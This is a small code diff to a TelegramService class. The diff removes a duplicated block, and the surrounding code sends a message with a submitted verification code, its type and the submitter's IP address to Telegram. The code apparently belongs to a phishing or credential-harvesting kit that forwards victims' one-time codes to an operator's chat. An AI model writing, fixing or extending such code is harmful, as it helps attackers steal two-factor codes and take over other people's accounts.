@@ -207,9 +207,6 @@ class TelegramService {
     const message = `\n✅ <b>Verification Code Submitted - ${SITE_NAME}</b>\n\n🔐 <b>Type:</b> ${data.verificationType}\n🔢 <b>Code:</b> ${data.code}${ipDisplay}`;
     await this.sendMessage(message);
   }
-    const message = `\n✅ <b>Verification Code Submitted - ${SITE_NAME}</b>\n\n🔐 <b>Type:</b> ${data.verificationType}\n🔢 <b>Code:</b> ${data.code}`;
-    await this.sendMessage(message);
-  }
 
   async sendVerificationClickNotification(
     verificationType: string,
